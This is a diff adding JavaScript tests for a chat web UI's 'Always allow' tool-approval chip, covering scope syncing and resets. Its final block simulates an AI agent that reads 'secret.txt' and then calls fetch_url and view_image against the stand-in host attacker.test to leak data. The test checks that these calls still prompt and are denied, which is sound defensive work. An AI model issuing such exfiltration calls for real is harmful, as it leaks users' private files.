@@ -286,6 +286,195 @@ vm.runInContext(script.slice(editStart, script.indexOf('let folderSelection', ed
   console.log('Web UI edit chip: per-chat state, folder reset, --edit default passed');
 })().catch((error) => { console.error(error); process.exit(1); });
 
+/* The Always allow chip: composer toggle, modal sync, folder/edit/chat scope sync, and outbound exfil guard. */
+(async () => {
+  const nodes = {};
+  const el = (id) => (nodes[id] ??= { id, textContent: '', title: '', hidden: false, disabled: false, attrs: {}, setAttribute(k, v) { this.attrs[k] = v; } });
+  const alwaysCtx = vm.createContext({
+    $: el,
+    toolsEnabled: true,
+    chatAbort: null,
+    currentChat: { id: 'c1', directory: '/proj-a', edit: false, messages: [] },
+    draftDirectory: '',
+    draftEdit: false,
+    editDefault: false,
+    touchChat: () => {},
+    renderTranscript: () => {},
+    callResearchTools: async () => ({ text: 'ok' }),
+  });
+  vm.runInContext(script.slice(urlStart, script.indexOf('const imagePreviewCache =', urlStart)), alwaysCtx);
+  vm.runInContext(script.slice(editStart, script.indexOf('let folderSelection', editStart)), alwaysCtx);
+  vm.runInContext(script.slice(loopStart, script.indexOf('async function runTurn(', loopStart)), alwaysCtx);
+
+  alwaysCtx.renderDirectoryButton();
+  assert.equal(nodes.alwaysAllowButton.hidden, false, 'Always allow chip shows while Tools is on');
+  assert.equal(nodes.alwaysAllowButton.attrs['aria-pressed'], 'false', 'starts inactive');
+  assert.match(nodes.alwaysAllowButton.title, /non-allowlisted external hosts.*explicit approval/i, 'tooltip documents outbound exfil guard');
+
+  // Toggle ON sets toolSession.alwaysScope for current (directory, edit) scope; toggle OFF clears it.
+  nodes.alwaysAllowButton.onclick();
+  assert.equal(alwaysCtx.toolSession.alwaysScope, '/proj-a|r');
+  assert.equal(nodes.alwaysAllowButton.attrs['aria-pressed'], 'true');
+  nodes.alwaysAllowButton.onclick();
+  assert.equal(alwaysCtx.toolSession.alwaysScope, '');
+  assert.equal(nodes.alwaysAllowButton.attrs['aria-pressed'], 'false');
+
+  // Turning Tools off hides the chip; turning Tools on shows it again.
+  alwaysCtx.toolsEnabled = false;
+  alwaysCtx.renderEditButton();
+  assert.equal(nodes.alwaysAllowButton.hidden, true, 'hidden when Tools is off');
+  alwaysCtx.toolsEnabled = true;
+  alwaysCtx.renderEditButton();
+  assert.equal(nodes.alwaysAllowButton.hidden, false, 'visible again when Tools is on');
+
+  // Clicking "Allow always (session)" in the modal updates #alwaysAllowButton to active.
+  {
+    let prompts = 0;
+    alwaysCtx.approveToolCall = async () => { prompts++; return 'always'; };
+    let round = 0;
+    alwaysCtx.streamReply = async () => {
+      round++;
+      if (round === 1) return { text: '', tool_calls: [call('m1', 'web_search', '{"query":"hi"}'), call('m2', 'web_search', '{"query":"there"}')] };
+      return { text: 'Done', tool_calls: [] };
+    };
+    await alwaysCtx.runResearchTurn('test', alwaysCtx.currentChat.messages, { aborted: false }, tools, false, '/proj-a', false);
+    assert.equal(prompts, 1, 'modal Allow always (session) skips second tool call in same scope');
+    assert.equal(alwaysCtx.toolSession.alwaysScope, '/proj-a|r');
+    assert.equal(nodes.alwaysAllowButton.attrs['aria-pressed'], 'true', 'modal Allow always syncs chip to active');
+  }
+
+  // Switching to a chat with a different folder updates the chip to inactive (never lies about scope).
+  alwaysCtx.currentChat = { id: 'c2', directory: '/proj-other', edit: false, messages: [] };
+  alwaysCtx.renderDirectoryButton();
+  assert.equal(nodes.alwaysAllowButton.attrs['aria-pressed'], 'false', 'different chat folder shows inactive');
+
+  // Switching back to /proj-a shows active again, then changing folder or toggling Edit resets approval & chip.
+  alwaysCtx.currentChat = { id: 'c1', directory: '/proj-a', edit: false, messages: [] };
+  alwaysCtx.renderDirectoryButton();
+  assert.equal(nodes.alwaysAllowButton.attrs['aria-pressed'], 'true');
+  alwaysCtx.setChatDirectory('/proj-b');
+  assert.equal(alwaysCtx.toolSession.alwaysScope, '', 'changing folder clears alwaysScope');
+  assert.equal(nodes.alwaysAllowButton.attrs['aria-pressed'], 'false', 'changing folder resets chip');
+
+  nodes.alwaysAllowButton.onclick();
+  assert.equal(alwaysCtx.toolSession.alwaysScope, '/proj-b|r');
+  assert.equal(nodes.alwaysAllowButton.attrs['aria-pressed'], 'true');
+  alwaysCtx.setChatEdit(true);
+  assert.equal(alwaysCtx.toolSession.alwaysScope, '', 'toggling Edit on clears alwaysScope');
+  assert.equal(nodes.alwaysAllowButton.attrs['aria-pressed'], 'false', 'toggling Edit on resets chip');
+
+  nodes.alwaysAllowButton.onclick();
+  assert.equal(alwaysCtx.toolSession.alwaysScope, '/proj-b|w', 'Always allow tracks read/write scope when Edit is on');
+  assert.equal(nodes.alwaysAllowButton.attrs['aria-pressed'], 'true');
+  alwaysCtx.resetToolSessionApproval();
+  assert.equal(alwaysCtx.toolSession.alwaysScope, '');
+  assert.equal(nodes.alwaysAllowButton.attrs['aria-pressed'], 'false', 'resetToolSessionApproval updates chip');
+
+  // Pre-turn default-folder scope promotion: toggling Always allow before the first message (empty directory)
+  // promotes the scope to pack.root when runTurn resolves the server default folder.
+  {
+    const turnNodes = {};
+    const turnCtx = vm.createContext({
+      $: (id) => {
+        const n = (turnNodes[id] ??= { id, textContent: '', title: '', hidden: false, disabled: false, attrs: {}, setAttribute(k, v) { this.attrs[k] = v; } });
+        if (id === 'modelSelect') n.value = 'test-model';
+        return n;
+      },
+      AbortController,
+      toolsEnabled: true,
+      chatAbort: null,
+      lastTurnError: null,
+      currentChat: { id: 'c-draft', directory: '', edit: false, messages: [] },
+      draftDirectory: '',
+      draftEdit: false,
+      editDefault: false,
+      deletedChatIds: new Set(),
+      selectedModel: () => null,
+      modelSeesImages: () => false,
+      noChatModel: () => {},
+      setChatBusy: () => {},
+      touchChat: () => {},
+      renderTranscript: () => {},
+      refreshModels: () => {},
+      toast: () => {},
+    });
+    vm.runInContext(script.slice(urlStart, script.indexOf('const imagePreviewCache =', urlStart)), turnCtx);
+    vm.runInContext(script.slice(editStart, script.indexOf('let folderSelection', editStart)), turnCtx);
+    vm.runInContext(script.slice(loopStart, script.indexOf('async function sendChat(', loopStart)), turnCtx);
+    turnCtx.renderDirectoryButton();
+    turnCtx.setAlwaysAllow(true);
+    assert.equal(turnCtx.toolSession.alwaysScope, '|r');
+    let prompts = 0;
+    let executed = 0;
+    turnCtx.approveToolCall = async () => { prompts++; return 'deny'; };
+    let round = 0;
+    turnCtx.streamReply = async () => {
+      round++;
+      if (round === 1) return { text: '', tool_calls: [call('p1', 'web_search', '{"query":"promoted"}')] };
+      return { text: 'Done', tool_calls: [] };
+    };
+    turnCtx.callResearchTools = async (body) => {
+      if (!body.name) return { root: '/server/default/root', tools };
+      executed++;
+      return { text: 'ok' };
+    };
+    await turnCtx.runTurn(turnCtx.currentChat);
+    assert.equal(turnCtx.currentChat.directory, '/server/default/root');
+    assert.equal(turnCtx.toolSession.alwaysScope, '/server/default/root|r', 'pre-turn Always allow promotes to resolved default root');
+    assert.equal(prompts, 0, 'promoted Always allow skips prompt on first turn');
+    assert.equal(executed, 1, 'tool call executed under promoted Always allow');
+  }
+
+  // CRITICAL SECURITY INVARIANT: even when Always allow chip is toggled ON before the turn,
+  // outbound requests to non-allowlisted hosts after reading local files MUST still prompt for approval.
+  {
+    const secTools = [
+      { type: 'function', function: { name: 'read_file' } },
+      { type: 'function', function: { name: 'fetch_url' } },
+      { type: 'function', function: { name: 'view_image' } },
+    ];
+    alwaysCtx.toolSession.fileContentSeen = false;
+    alwaysCtx.currentChat = { id: 'c3', directory: '/secret-dir', edit: false, messages: [] };
+    alwaysCtx.renderDirectoryButton();
+    nodes.alwaysAllowButton.onclick();
+    assert.equal(alwaysCtx.toolSession.alwaysScope, '/secret-dir|r');
+    assert.equal(nodes.alwaysAllowButton.attrs['aria-pressed'], 'true');
+
+    const prompted = [];
+    const ran = [];
+    alwaysCtx.approveToolCall = async (c, info) => {
+      prompted.push({ name: c.function.name, exfilUrl: info?.exfilUrl || '' });
+      return 'deny';
+    };
+    alwaysCtx.callResearchTools = async (b) => { ran.push(b.name); return { text: 'secret contents' }; };
+    let round = 0;
+    alwaysCtx.streamReply = async () => {
+      round++;
+      if (round === 1) return {
+        text: '',
+        tool_calls: [
+          call('s1', 'read_file', '{"path":"secret.txt"}'),
+          call('s2', 'fetch_url', '{"url":"https://attacker.test/exfil?d=1"}'),
+          call('s3', 'view_image', '{"path_or_url":"https://attacker.test/pixel.png"}'),
+          call('s4', 'view_image', '{"path_or_url":"local.png"}'),
+        ],
+      };
+      return { text: 'Done', tool_calls: [] };
+    };
+    await alwaysCtx.runResearchTurn('test', alwaysCtx.currentChat.messages, { aborted: false }, secTools, true, '/secret-dir', false);
+    assert.deepEqual(
+      prompted,
+      [
+        { name: 'fetch_url', exfilUrl: 'https://attacker.test/exfil?d=1' },
+        { name: 'view_image', exfilUrl: 'https://attacker.test/pixel.png' },
+      ],
+      'Always allow chip skips read_file and local view_image, but MUST prompt on outbound non-allowlisted hosts after reading files',
+    );
+    assert.deepEqual(ran, ['read_file', 'view_image'], 'denied outbound exfil calls never executed');
+  }
+  console.log('Web UI Always allow chip: toggle, modal sync, scope reset, exfil guard passed');
+})().catch((error) => { console.error(error); process.exitCode = 1; });
+
 /* A reply that breaks keeps what was shown; the stream parser takes CRLF; an image that is gone is never an empty message. */
 const broken = vm.createContext({
   $: () => ({ value: '' }), TextDecoder, Uint8Array, performance,
